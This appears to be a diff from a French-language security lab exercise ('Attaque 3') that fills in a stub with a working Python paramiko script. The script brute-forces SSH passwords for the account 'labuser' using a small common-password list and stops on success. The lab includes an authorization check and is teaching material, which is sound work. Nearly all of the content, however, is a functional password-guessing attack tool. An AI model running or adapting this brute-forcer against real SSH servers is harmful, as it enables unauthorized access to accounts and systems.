@@ -1,20 +1,34 @@
-"""Attaque 3 — Force brute SSH (A COMPLETER en semaine 2).
-Objectif : tester une petite liste de mots de passe sur le compte 'labuser'.
-
-Etapes a implementer avec paramiko :
-  1. assert_authorized(TARGET)
-  2. definir une liste bornee de mots de passe (inclure 'Password123' qui doit reussir)
-  3. pour chaque mot de passe : tenter client.connect(TARGET, port=SSH_PORT,
-     username='labuser', password=pwd, timeout=3)
-  4. si la connexion reussit : afficher le mot de passe trouve et s'arreter.
-  5. fermer proprement chaque connexion (try/finally).
-"""
+"""Attaque 3 — Force brute SSH sur le compte 'labuser' (version laboratoire)."""
+import paramiko
 from config import TARGET, SSH_PORT, assert_authorized
-# import paramiko
+
+
+def tente_connexion(target, user, pwd):
+    client = paramiko.SSHClient()
+    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    try:
+        client.connect(target, port=SSH_PORT, username=user, password=pwd,
+                       timeout=3, allow_agent=False, look_for_keys=False)
+        return True
+    except paramiko.AuthenticationException:
+        return False
+    finally:
+        client.close()
+
 
 def brute_ssh(target, user="labuser", passwords=None):
     assert_authorized(target)
-    raise NotImplementedError("A implementer en semaine 2 — voir les etapes ci-dessus.")
+    if passwords is None:
+        passwords = ["admin", "123456", "root", "toor", "letmein", "qwerty", "Password123"]
+    print(f"[brute] Cible {user}@{target}:{SSH_PORT} — {len(passwords)} essais...")
+    for pwd in passwords:
+        print(f"  essai : {pwd}")
+        if tente_connexion(target, user, pwd):
+            print(f"[brute] SUCCES — mot de passe trouve : '{pwd}'")
+            return pwd
+    print("[brute] Echec.")
+    return None
+
 
 if __name__ == "__main__":
     brute_ssh(TARGET)
